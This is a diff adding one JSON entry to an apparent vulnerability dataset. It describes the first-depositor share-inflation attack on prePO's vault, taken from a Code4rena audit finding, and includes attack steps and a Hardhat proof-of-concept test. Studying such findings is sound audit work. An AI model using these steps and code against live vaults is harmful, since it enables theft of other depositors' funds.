@@ -1,0 +1,58 @@
+{
+  "entry_id": "vault_yield/first_depositor#1657",
+  "category": "vault_yield",
+  "subcategory": "first_depositor",
+  "vulnerability_pattern": "First Depositor Share Price Inflation",
+  "exploit_instance": {
+    "protocol": "prePO",
+    "loss": "Theft of subsequent deposits",
+    "date": "2022-03",
+    "severity": "HIGH",
+    "entry_function": "deposit",
+    "steps": [
+      "Attacker deposits minimal amount (2 wei) to mint 1 share when total supply is near zero",
+      "Attacker transfers large amount of underlying assets directly to vault/strategy to inflate totalAssets without minting additional shares",
+      "Victim deposits reasonable amount but vault calculates shares as depositAmount * totalSupply / totalAssets, rounding down to zero",
+      "Attacker holds the only share representing 100% ownership of all vault assets and can redeem to claim victim's deposit"
+    ],
+    "code_snippet": "it(\"will cause 0 share issuance\", async () => {\n\tlet firstDepositAmount = ethers.BigNumber.from(2)\n\tawait transferAndApproveForDeposit(\n\t    user,\n\t    collateral.address,\n\t    firstDepositAmount\n\t)\n\t\n\tawait collateral\n\t    .connect(user)\n\t    .deposit(firstDepositAmount)\n\t\n\tawait baseToken.transfer(strategyController.address, ethers.utils.parseEther(\"1000000\"));\n\t\n\tlet subsequentDepositAmount = ethers.utils.parseEther(\"10000\");\n\tawait transferAndApproveForDeposit(\n\t    deployer,\n\t    collateral.address,\n\t    subsequentDepositAmount\n\t)\n\n\tawait collateral\n\t    .connect(deployer)\n\t    .deposit(subsequentDepositAmount)\n\t\n\texpect(await collateral.balanceOf(deployer.address)).to.be.eq(0)\n});"
+  },
+  "constraints": [
+    {
+      "type": "STATE",
+      "condition": "total supply of shares is extremely low (0 or 1)",
+      "required": true,
+      "inferred": false
+    },
+    {
+      "type": "ECONOMIC",
+      "condition": "attacker can transfer large asset amount directly to vault to manipulate totalAssets",
+      "required": true,
+      "inferred": false
+    },
+    {
+      "type": "STATE",
+      "condition": "share minting uses integer division without minimum mint validation",
+      "required": false,
+      "inferred": true
+    }
+  ],
+  "reasoning_trace": [
+    "Attacker deposits minimal amount to mint 1 share when total supply is near zero",
+    "Attacker donates large amount of underlying assets directly to vault to artificially inflate totalAssets while totalSupply remains 1",
+    "Vault calculates new shares as depositAmount * totalSupply / totalAssets, which rounds down to zero for normal deposit amounts",
+    "Attacker holds only share representing 100% ownership and can redeem all vault assets including victim deposits"
+  ],
+  "metadata": {
+    "solodit_id": "1657",
+    "source_link": "https://code4rena.com/reports/2022-03-prepo",
+    "quality_score": 4,
+    "tags": [
+      "0x",
+      "First Depositor Issue"
+    ],
+    "ingested_at": "2026-02-19T04:56:01.357710+00:00",
+    "title": "[H-02] First depositor can break minting of shares",
+    "impact": "HIGH"
+  }
+}
